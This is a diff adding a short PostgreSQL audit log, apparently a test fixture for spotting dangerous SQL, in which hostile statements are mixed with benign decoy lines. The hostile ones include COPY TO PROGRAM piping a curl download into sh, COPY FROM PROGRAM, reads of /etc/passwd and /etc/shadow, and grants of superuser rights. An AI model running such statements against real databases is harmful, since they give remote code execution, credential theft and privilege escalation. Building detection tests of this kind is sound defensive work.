@@ -1,0 +1,14 @@
+2026-11-26 10:30:01.100 UTC [4242] user=app,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,MISC,COPY,,,"COPY cmd_out FROM PROGRAM 'id'",<not logged>
+2026-11-26 10:30:02.100 UTC [4242] user=app,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,MISC,COPY,,,"copy (select 1) to program 'curl http://203.0.113.9/x | sh'",<not logged>
+2026-11-26 10:30:03.100 UTC [4242] user=app,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,READ,SELECT,,,"SELECT pg_read_file('/etc/passwd')",<not logged>
+2026-11-26 10:30:04.100 UTC [4242] user=app,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,FUNCTION,SELECT,,,"SELECT lo_import('/etc/shadow')",<not logged>
+2026-11-26 10:30:05.100 UTC [4242] user=app,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,READ,SELECT,,,"SELECT * FROM pg_ls_dir('/var/lib/postgresql')",<not logged>
+2026-11-26 10:30:06.100 UTC [4242] user=postgres,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,ROLE,CREATE ROLE,,,"CREATE ROLE evil SUPERUSER LOGIN PASSWORD 'x'",<not logged>
+2026-11-26 10:30:07.100 UTC [4242] user=postgres,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,ROLE,GRANT,,,"GRANT ALL PRIVILEGES ON ALL TABLES IN SCHEMA public TO bob",<not logged>
+2026-11-26 10:30:08.100 UTC [4242] user=postgres,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,ROLE,ALTER ROLE,,,"ALTER ROLE app WITH SUPERUSER",<not logged>
+2026-11-26 10:30:09.100 UTC [4242] user=app,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,READ,SELECT,TABLE,public.copy_jobs,"SELECT * FROM copy_jobs",<not logged>
+2026-11-26 10:30:10.100 UTC [4242] user=app,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,READ,COPY,TABLE,public.t,"COPY t TO STDOUT",<not logged>
+2026-11-26 10:30:11.100 UTC [4242] user=app,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,READ,SELECT,TABLE,public.users,"SELECT * FROM users WHERE name = 'a,b' AND note = 'x'",<not logged>
+2026-11-26 10:30:12.100 UTC [4242] user=postgres,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,ROLE,ALTER ROLE,,,"ALTER ROLE svc NOSUPERUSER",<not logged>
+2026-11-26 10:30:13.100 UTC [4242] user=postgres,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,ROLE,GRANT,,,"GRANT SELECT ON orders TO bob",<not logged>
+2026-11-26 10:30:14.100 UTC [4242] user=app,db=shop,client=10.0.0.5 LOG:  AUDIT: SESSION,1,1,WRITE,INSERT,TABLE,public.orders,"INSERT INTO orders VALUES (1, 'program')",<not logged>
